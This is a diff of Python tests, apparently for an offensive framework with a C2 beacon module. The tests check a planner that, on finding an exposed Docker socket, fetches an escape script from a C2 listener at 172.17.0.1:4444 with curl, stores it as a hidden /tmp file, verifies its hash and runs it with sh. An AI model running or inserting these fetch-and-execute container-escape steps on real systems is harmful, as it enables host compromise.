@@ -170,12 +170,21 @@ class TestDockerEscapePlan:
 
     def test_escape_when_socket_present(self, monkeypatch, tmp_path):
         import core.config as config
+        from modules import beacon_loop as bl
 
         monkeypatch.setattr(config, "load_payload", lambda: {"lhost": "172.17.0.1", "c2_port": "4444"})
         records = self._records("srwxr-xr-x 1 root root 0 /var/run/docker.sock")
-        plan = docker_escape_plan("docker escape", "linux", records, sessions_dir=tmp_path)
-        assert any("curl -sk https://172.17.0.1:4444/s/docker_escape.sh" in c for c in plan)
-        assert plan[-1] == ESCAPE_RUN_COMMAND
+        fetch_plan = docker_escape_plan("docker escape", "linux", records, sessions_dir=tmp_path)
+        assert len(fetch_plan) == 1
+        assert fetch_plan[0].startswith("curl -fsS --proto =https --tlsv1.2 https://172.17.0.1:4444/s/docker_escape.sh?sha256=")
+        assert " -k " not in fetch_plan[0]
+        digest = bl._escape_script_digest()
+        remote_path = f"/tmp/.lz_{digest[:16]}.sh"
+        verify = f"sha256sum {remote_path}"
+        fetched = records + [{"command": fetch_plan[0], "output": ""}]
+        assert docker_escape_plan("docker escape", "linux", fetched, sessions_dir=tmp_path) == [verify]
+        verified = fetched + [{"command": verify, "output": f"{digest}  {remote_path}"}]
+        assert docker_escape_plan("docker escape", "linux", verified, sessions_dir=tmp_path) == [f"sh {remote_path}"]
 
     def test_stage_tracks_source_updates(self, monkeypatch, tmp_path):
         from modules import beacon_loop as bl
@@ -190,9 +199,13 @@ class TestDockerEscapePlan:
         assert docker_escape_plan("docker escape", "linux", records, sessions_dir=tmp_path) == []
 
     def test_already_ran_is_skipped(self, monkeypatch, tmp_path):
+        from modules import beacon_loop as bl
+
+        digest = bl._escape_script_digest()
+        remote_path = f"/tmp/.lz_{digest[:16]}.sh"
         records = self._records(
             "srwxr-xr-x 1 root root 0 /var/run/docker.sock",
-            extra=[{"command": ESCAPE_RUN_COMMAND, "output": "proof"}],
+            extra=[{"command": f"sh {remote_path}", "output": "proof"}],
         )
         assert docker_escape_plan("docker escape", "linux", records, sessions_dir=tmp_path) == []
 
